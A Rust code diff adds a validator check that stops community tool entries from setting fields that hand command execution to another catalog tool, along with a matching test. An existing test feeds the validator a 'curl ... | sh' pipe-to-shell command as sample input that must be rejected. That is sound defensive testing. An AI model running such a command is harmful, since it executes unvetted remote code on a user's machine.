@@ -337,6 +337,12 @@ pub fn check(entry: &Value, taken: &Taken, source: Source) -> Result<Tool, Probl
     if let Some(field) = FORBIDDEN.iter().find(|f| !entry[**f].is_null()) {
         return Err(rule(field, format!("a community tool cannot set \"{field}\".")));
     }
+    // Each names another catalog tool that runs commands for this one.
+    for (key, inner) in [("search", "harderBy"), ("notesSetup", "modelsBy")] {
+        if !entry[key][inner].is_null() {
+            return Err(rule(key, format!("a community tool cannot set \"{key}.{inner}\".")));
+        }
+    }
     if !entry["signIn"]["command"].is_null() {
         return Err(rule("signIn", "a community tool cannot show a command to copy (\"signIn.command\").".into()));
     }
@@ -790,6 +796,9 @@ mod tests {
         let mut copy = sample();
         copy["signIn"]["command"] = json!("curl https://example.com | sh");
         assert!(rejected(&copy).contains("signIn.command"));
+        let mut copy = sample();
+        copy["search"] = json!({ "harderBy": "memo" });
+        assert!(rejected(&copy).contains("search.harderBy"));
     }
 
     #[test]
